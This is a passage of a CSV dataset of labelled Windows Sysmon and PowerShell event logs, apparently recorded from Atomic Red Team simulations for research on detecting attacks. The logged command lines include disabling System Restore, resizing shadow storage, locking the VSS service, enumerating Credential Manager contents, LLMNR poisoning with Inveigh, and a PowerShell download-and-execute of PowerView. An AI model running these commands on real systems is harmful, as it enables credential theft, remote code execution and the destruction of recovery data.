+ParentUser: DESKTOP-43B3OH1\xcy",ca505042cfddb19c558c1495d77c920180d87e08fcffd6a3b355696e40243c1f,2024-09-10T23:28:33.7695078Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.63247854,True
+T1490_malicious_logs(GT).txt:23,T1490,Atomic Test #9 - Disable System Restore Through Registry,Log4,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,513064,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:28:33 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:28:33.406
+ProcessGuid: {6f6dba56-d621-66e0-28a7-3c0000001700}
+ProcessId: 142864
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: reg  add ""HKLM\SOFTWARE\Policies\Microsoft\Windows NT\SystemRestore"" /v ""DisableConfig"" /t ""REG_DWORD"" /d ""1"" /f
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy",0a91811c7153738b599794493d443c6f9ffd8c61b5978d1d77d15dcf6016c698,2024-09-10T23:28:33.4191288Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.45260948,True
+T1490_malicious_logs(GT).txt:25,T1490,Atomic Test #10 - Windows - vssadmin Resize Shadowstorage Volume,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,515408,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:29:00 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:29:00.492
+ProcessGuid: {6f6dba56-d63c-66e0-54a7-3c0000001700}
+ProcessId: 144004
+Image: C:\Windows\System32\vssadmin.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Command Line Interface for Microsoft® Volume Shadow Copy Service 
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: VSSADMIN.EXE
+CommandLine: ""C:\Windows\system32\vssadmin.exe"" resize shadowstorage /For=C: /On=C: /MaxSize=20%%
+CurrentDirectory: E:\Experiment\Windows-Hacker-Attack-Program\caldera\T1053.005-Scheduled-Task\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=AAFE91BDC580260E4EF7FABC6B273FF0AE1E703F,MD5=B58073DB8892B67A672906C9358020EC,SHA256=8C1FABCC2196E4D096B7D155837C5F699AD7F55EDBF84571E4F8E03500B7A8B0,IMPHASH=C1EDC431CD345F0A0F32019895D13FCE
+ParentProcessGuid: {6f6dba56-c92c-66d7-881d-2d0000001700}
+ParentProcessId: 10628
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy",47b1adcf09e36250ed2875ff1686b243f2e4eb23a926afa96a5ac0498ed9b414,2024-09-10T23:29:00.4989119Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.3658341,True
+T1490_malicious_logs(GT).txt:27,T1490,Atomic Test #11 - Modify VSS Service Permissions,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1490_malicious_logs(GT).txt,517934,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/11/2024 07:29:20 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-10 23:29:20.081
+ProcessGuid: {6f6dba56-d650-66e0-82a7-3c0000001700}
+ProcessId: 139236
+Image: C:\Windows\System32\sc.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Service Control Manager Configuration Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: sc.exe
+CommandLine: sc  sdset VSS D:(D;;GA;;;NU)(D;;GA;;;WD)(D;;GA;;;AN)S:(AU;FA;GA;;;WD)(AU;OIIOFA;GA;;;WD)
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=B4979A9F970029889713D756C3F123643DDE73DA,MD5=3FB5CF71F7E7EB49790CB0E663434D80,SHA256=41F067C3A11B02FE39947F9EBA68AE5C7CB5BD1872A6009A4CD1506554A9ABA9,IMPHASH=803254E010814E69947095A2725B2AFD
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy",7c5f1456a6ee2fa06b0497a1b8e98692e08a9f26de075e49665043b55992e21f,2024-09-10T23:29:20.0898647Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1490\T1490.evtx,0.63247854,True
+T1555_malicious_logs(GT).txt:3,T1555,Atomic Test #4 - Enumerate credentials from Windows Credential Manager using vaultcmd.exe [Windows Credentials],Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1555_malicious_logs(GT).txt,143851,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 05:51:11 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 21:51:11.364
+ProcessGuid: {6f6dba56-334f-66d6-f05d-2a0000001700}
+ProcessId: 7464
+Image: C:\Windows\System32\VaultCmd.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Vault cmdline Program
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: VAULTCMD.EXE
+CommandLine: ""C:\Windows\system32\VaultCmd.exe"" ""/listcreds:Windows Credentials"" /all
+CurrentDirectory: E:\Download\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-cddf-66bd-ef4c-6e0000000000}
+LogonId: 0x6E4CEF
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: SHA1=95AE738AB6B2CC92D88E3DEBBAACDD924BC27F5E,MD5=5F69F4F8683151A59C5A11265B4A3C96,SHA256=EDC1B6A3E4FDE216A323329E35F4192B0F49BC68285EE67036DEFF9E94C4E33A,IMPHASH=692BBD94F45AD2DFEFD2A3DA11FCCE0F
+ParentProcessGuid: {6f6dba56-2e37-66d6-a454-2a0000001700}
+ParentProcessId: 108044
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy",7a6267bb08a0c549e5628252f3a95880b980dde15f43ccd9c81e300234f4f09c,2024-09-02T21:51:11.3653405Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1555\T1555.evtx,0.3658341,True
+T1555_malicious_logs(GT).txt:4,T1555,Atomic Test #4 - Enumerate credentials from Windows Credential Manager using vaultcmd.exe [Windows Credentials],Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1555_malicious_logs(GT).txt,132794,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 05:49:42 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 21:49:42.710
+ProcessGuid: {6f6dba56-32f6-66d6-395d-2a0000001700}
+ProcessId: 105796
+Image: C:\Windows\System32\VaultCmd.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Vault cmdline Program
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: VAULTCMD.EXE
+CommandLine: ""C:\Windows\system32\VaultCmd.exe"" ""/listcreds:Windows Credentials"" /all
+CurrentDirectory: E:\Download\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-cddf-66bd-ef4c-6e0000000000}
+LogonId: 0x6E4CEF
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: SHA1=95AE738AB6B2CC92D88E3DEBBAACDD924BC27F5E,MD5=5F69F4F8683151A59C5A11265B4A3C96,SHA256=EDC1B6A3E4FDE216A323329E35F4192B0F49BC68285EE67036DEFF9E94C4E33A,IMPHASH=692BBD94F45AD2DFEFD2A3DA11FCCE0F
+ParentProcessGuid: {6f6dba56-2e37-66d6-a454-2a0000001700}
+ParentProcessId: 108044
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy",3e563e5385192eeda4987681a29a1074f4d7bb5577d72c32afe97bdfa4ab9706,2024-09-02T21:49:42.7119020Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1555\T1555.evtx,0.3658341,True
+T1555_malicious_logs(GT).txt:6,T1555,Atomic Test #5 - Enumerate credentials from Windows Credential Manager using vaultcmd.exe [Web Credentials],Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1555_malicious_logs(GT).txt,133326,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 05:49:53 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 21:49:53.338
+ProcessGuid: {6f6dba56-3301-66d6-425d-2a0000001700}
+ProcessId: 104644
+Image: C:\Windows\System32\VaultCmd.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Vault cmdline Program
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: VAULTCMD.EXE
+CommandLine: ""C:\Windows\system32\VaultCmd.exe"" ""/listcreds:Web Credentials"" /all
+CurrentDirectory: E:\Download\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-cddf-66bd-ef4c-6e0000000000}
+LogonId: 0x6E4CEF
+TerminalSessionId: 1
+IntegrityLevel: High
+Hashes: SHA1=95AE738AB6B2CC92D88E3DEBBAACDD924BC27F5E,MD5=5F69F4F8683151A59C5A11265B4A3C96,SHA256=EDC1B6A3E4FDE216A323329E35F4192B0F49BC68285EE67036DEFF9E94C4E33A,IMPHASH=692BBD94F45AD2DFEFD2A3DA11FCCE0F
+ParentProcessGuid: {6f6dba56-2e37-66d6-a454-2a0000001700}
+ParentProcessId: 108044
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy",9e143a3ec684d3d58e89047cda024b10b7a0385ff8242bf2f6131cd6b8c9bbe8,2024-09-02T21:49:53.3393306Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1555\T1555.evtx,0.3658341,True
+T1557_001_malicious_logs(GT).txt:1,T1557.001,Atomic Test #1 - LLMNR Poisoning with Inveigh (PowerShell),Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1557_001_malicious_logs(GT).txt,3251,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:38:59 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Invoke-Inveigh -ConsoleOutput Y -NBNS Y -MDNS Y -HTTPS Y -PROXY Y
+
+ScriptBlock ID: 14e64d68-2936-4c16-935d-f2688c663f6f
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1557.001\T1557_001_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",769f414d04c4dd05fa3c13b46bce114251fc6506250eaf5e1f5139e31af6de7b,2024-10-02T03:38:59.2508970Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1557.001\T1557_001_powershell.evtx,0.3658341,True
+T1592_001_malicious_logs(GT).txt:1,T1592.001,Atomic Test #1 - Enumerate PlugNPlay Camera,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1592_001_malicious_logs(GT).txt,2484,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/01/2024 02:33:08 PM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Get-CimInstance -Query ""SELECT * FROM Win32_PnPEntity WHERE (PNPClass = 'Image' OR PNPClass = 'Camera')""
+
+ScriptBlock ID: 4137023d-be8d-4fe4-83fc-272be491acac
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2\T1592.001\T1592_001_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",9d5bebb94b0d93d863f9ba2a79849b42126e2a1f265c8b307b5412772c72e769,2024-10-01T06:33:08.3621640Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1592.001\T1592_001_powershell.evtx,0.3658341,True
+T1615_malicious_logs(GT).txt:1,T1615,Atomic Test #1 - Display group policy information via gpresult,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1615_malicious_logs(GT).txt,461901,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/04/2024 10:57:23 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-04 02:57:23.949
+ProcessGuid: {6f6dba56-cc93-66d7-7423-2d0000001700}
+ProcessId: 110552
+Image: C:\Windows\System32\gpresult.exe
+FileVersion: 10.0.19041.4355 (WinBuild.160101.0800)
+Description: Query Group Policy RSOP Data
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: gprslt.exe
+CommandLine: gpresult  /z
+CurrentDirectory: C:\Windows\system32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=33AAF224AF455B2143BC4548B0609667711D456D,MD5=5B309BB8DE2AE2CF10DA0F30A4F790DC,SHA256=53D27F35B5CBF7EFE1D96EF8D52475E1E6338BD16EA40B386F256DF4E4E30A24,IMPHASH=B8F5E5111C44133C2FA382992BBB3B11
+ParentProcessGuid: {6f6dba56-c9eb-66d7-e61e-2d0000001700}
+ParentProcessId: 109704
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: cmd
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1615\T1615.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",4ff2c6df7914b0d8f6a587b0b3d7f37f8459a1760079d9eb1ded3c6553ec7530,2024-09-04T02:57:23.9531982Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1615\T1615.evtx,0.3658341,True
+T1615_malicious_logs(GT).txt:2,T1615,Atomic Test #1 - Display group policy information via gpresult,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1615_malicious_logs(GT).txt,465914,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/04/2024 10:57:59 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-04 02:57:59.468
+ProcessGuid: {6f6dba56-ccb7-66d7-b323-2d0000001700}
+ProcessId: 110200
+Image: C:\Windows\System32\gpresult.exe
+FileVersion: 10.0.19041.4355 (WinBuild.160101.0800)
+Description: Query Group Policy RSOP Data
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: gprslt.exe
+CommandLine: ""C:\Windows\System32\gpresult.exe"" 
+CurrentDirectory: C:\Windows\System32\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-3251-0c2102000000}
+LogonId: 0x2210C5132
+TerminalSessionId: 2
+IntegrityLevel: Medium
+Hashes: SHA1=33AAF224AF455B2143BC4548B0609667711D456D,MD5=5B309BB8DE2AE2CF10DA0F30A4F790DC,SHA256=53D27F35B5CBF7EFE1D96EF8D52475E1E6338BD16EA40B386F256DF4E4E30A24,IMPHASH=B8F5E5111C44133C2FA382992BBB3B11
+ParentProcessGuid: {6f6dba56-34a9-66d6-ac60-2a0000001700}
+ParentProcessId: 104996
+ParentImage: C:\Windows\explorer.exe
+ParentCommandLine: C:\Windows\Explorer.EXE
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1615\T1615.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",b3fa747df2619a8997c7b5171717274148cdb8f4e2930111442fb31881b539b8,2024-09-04T02:57:59.4768864Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1615\T1615.evtx,0.3658341,True
+T1615_malicious_logs(GT).txt:4,T1615,Atomic Test #2 - Get-DomainGPO to display group policy information via PowerView,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1615_malicious_logs(GT).txt,3127,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:32:57 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+powershell -nop -exec bypass -c ""IEX (New-Object Net.WebClient).DownloadString('https://github.com/BC-SECURITY/Empire/blob/86921fbbf4945441e2f9d9e7712c5a6e96eed0f3/empire/server/data/module_source/situational_awareness/network/powerview.ps1'); Get-DomainGPO""
+
+ScriptBlock ID: bd12b98d-492a-46b3-9d06-cfa686acc909
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1615\T1615_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",6abf9d465784697504c61f637b091c2358c0cb1786eec8e1f01ad963178d9c3f,2024-10-02T03:32:57.6482324Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1615\T1615_powershell.evtx,0.3658341,True
+T1615_malicious_logs(GT).txt:6,T1615,Atomic Test #3 - WinPwn - GPOAudit,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1615_malicious_logs(GT).txt,3164,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:33:22 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+GPOAudit -noninteractive -consoleoutput
+
+ScriptBlock ID: 780b8136-d76c-4993-8025-01c5e84a295c
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1615\T1615_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",a1d180eae698e651178a4d04a65250a3c08138f529d31af5b2ed060965ef0e32,2024-10-02T03:33:22.6926120Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1615\T1615_powershell.evtx,0.3658341,True
+T1615_malicious_logs(GT).txt:8,T1615,Atomic Test #4 - WinPwn - GPORemoteAccessPolicy,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1615_malicious_logs(GT).txt,3206,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:33:44 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+GPORemoteAccessPolicy -consoleoutput -noninteractive
+
+ScriptBlock ID: 9178082a-75dd-4944-bb43-0933a47977fa
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1615\T1615_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",3160c3025bb9a8e4af593c30274185c700b9a8c7bc3e2f6a91007c86f7f9967b,2024-10-02T03:33:44.7045018Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1615\T1615_powershell.evtx,0.3658341,True
+T1615_malicious_logs(GT).txt:10,T1615,Atomic Test #5 - MSFT Get-GPO Cmdlet,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1615_malicious_logs(GT).txt,3217,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:37:22 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Get-GPO -Domain $ENV:userdnsdomain -All >> $env:temp\GPO_Output.txt
+
+ScriptBlock ID: be31ea1d-b5c8-4189-aeb6-4386be3d70a6
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1615\T1615_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",362c9aa6250673913e2d202e02863a0e0ed9ddcd188a4e380588147363601b3e,2024-10-02T03:37:22.4878673Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1615\T1615_powershell.evtx,0.3658341,True
